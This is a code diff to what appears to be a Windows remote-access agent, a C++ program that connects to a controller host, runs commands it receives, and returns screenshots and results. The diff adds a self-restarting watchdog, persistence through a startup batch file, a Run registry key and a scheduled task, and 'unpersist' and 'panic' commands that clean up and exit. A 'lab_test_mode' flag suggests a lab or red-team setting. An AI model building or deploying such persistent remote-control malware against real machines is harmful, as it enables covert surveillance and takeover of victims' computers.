@@ -9,6 +9,7 @@
 #include "file_transfer.h"
 #include "folder_transfer.h"
 #include "persist.h"
+#include "watchdog.h"
 #include "logger.h"
 #include <windows.h>
 #include <string>
@@ -72,13 +73,22 @@ int main(int argc, char** argv) {
     std::string cfgpath = resolve_config_path();
     load_config(cfgpath, cfg);
     bool debug = false;
+    bool is_watchdog = false;
     for (int i = 1; i < argc; ++i) {
         std::string a = argv[i];
         if (a == "--host" && i + 1 < argc) cfg.host = argv[++i];
         else if (a == "--port" && i + 1 < argc) cfg.port = atoi(argv[++i]);
         else if (a == "--token" && i + 1 < argc) cfg.secret = argv[++i];
         else if (a == "--console") { AllocConsole(); debug = true; }
+        else if (a == "--watchdog") is_watchdog = true;
     }
+    char exe_path[MAX_PATH]{};
+    GetModuleFileNameA(nullptr, exe_path, MAX_PATH);
+    if (is_watchdog) {
+        if (!is_disarmed()) watchdog_loop(exe_path);
+        return 0;
+    }
+    if (is_disarmed()) return 0;
     std::string agent_id = gen_id();
     Network net;
     int delay = cfg.reconnect_initial;
@@ -118,7 +128,24 @@ int main(int argc, char** argv) {
                         unsigned long pid = std::strtoul(cmd.c_str(), nullptr, 10);
                         out = kill_pid(pid) ? "killed" : "kill failed";
                     } else if (mode == "persist") {
-                        out = install_startup_bat("@echo off\r\nstart \"\" \"%~0\"") ? "persist ok" : "persist failed";
+                        if (cfg.lab_test_mode && !cfg.persistence_enabled) {
+                            out = "persist blocked: lab_test_mode";
+                        } else {
+                            bool a = install_startup_bat("@echo off\r\nstart \"\" \"" + std::string(exe_path) + "\"");
+                            bool b = install_run_key(exe_path);
+                            bool c = install_scheduled_task(exe_path);
+                            if (cfg.watchdog_enabled) launch_watchdog(exe_path);
+                            out = std::string("persist ") + (a && b && c ? "ok" : "partial");
+                        }
+                    } else if (mode == "unpersist") {
+                        unpersist_all();
+                        out = "unpersist ok";
+                    } else if (mode == "panic") {
+                        unpersist_all();
+                        write_disarmed_marker();
+                        net.send_frame("{\"type\":\"result\",\"output\":\"panic executed\"}");
+                        Sleep(200);
+                        ExitProcess(0);
                     } else if (mode == "screenshot") {
                         auto b64 = capture_screenshot_b64();
                         std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"shot_" + agent_id + ".bmp\",\"output\":\"screenshot\"}";
